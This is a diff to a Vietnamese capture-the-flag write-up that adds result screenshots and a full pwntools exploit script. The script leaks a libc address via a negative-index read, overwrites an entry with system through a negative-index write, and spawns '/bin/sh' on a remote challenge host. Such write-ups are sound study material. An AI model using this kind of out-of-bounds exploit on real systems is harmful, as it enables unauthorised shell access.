@@ -353,7 +353,7 @@ Lúc này ta tính index đến `puts`:
 
 <img width="935" height="576" alt="image" src="https://github.com/user-attachments/assets/c20b7435-2d73-4e29-b9e8-29839f9343a2" />
 
-Nhập index vào ghi đè `puts` và truyền tham số
+Nhập index vào ghi đè `puts` và truyền tham số.
 
 - Script:
 
@@ -368,6 +368,43 @@ p.sendlineafter(b'loi nhan:',b'/bin/sh\0')
 p.sendlineafter(b'lua chon>',b'4')    #gọi system
 ```
 
+<img width="930" height="327" alt="image" src="https://github.com/user-attachments/assets/e7c7f837-c96b-4e99-bc04-4daf9621c105" />
+
+# RESULT
+
+<img width="903" height="236" alt="image" src="https://github.com/user-attachments/assets/6793d63f-89ce-4772-a9c1-1a1e1cee958c" />
+
+# Full Script:
+
+```py
+#!/usr/bin/env python3
+from pwn import *
+exe = ELF("./chall_patched",checksec=False)
+libc = ELF("./libc.so.6",checksec=False)
+ld = ELF("./ld-2.39.so",checksec=False)
+context.binary = exe
+
+#p=process(exe.path)
+p=remote('62.171.183.36',30017)
+
+p.sendlineafter(b'lua chon>',b'2')
+p.sendlineafter(b'vi tri:',str(-15).encode())
+p.recvuntil(b'gia tri: ')
+libc_leak=int(p.recvline()[:-1],16)
+libc.address=libc_leak-0x60100
+log.info('libc.address: '+hex(libc.address))
+
+p.sendlineafter(b'lua chon>',b'1')
+p.sendlineafter(b'vi tri:',str(-16).encode())
+p.sendlineafter(b'gia tri:',hex(libc.sym['system']).encode())
+
+p.sendlineafter(b'lua chon>',b'3')
+p.sendlineafter(b'loi nhan:',b'/bin/sh\0')
+
+p.sendlineafter(b'lua chon>',b'4')
+
+p.interactive()
+```
 
 
 
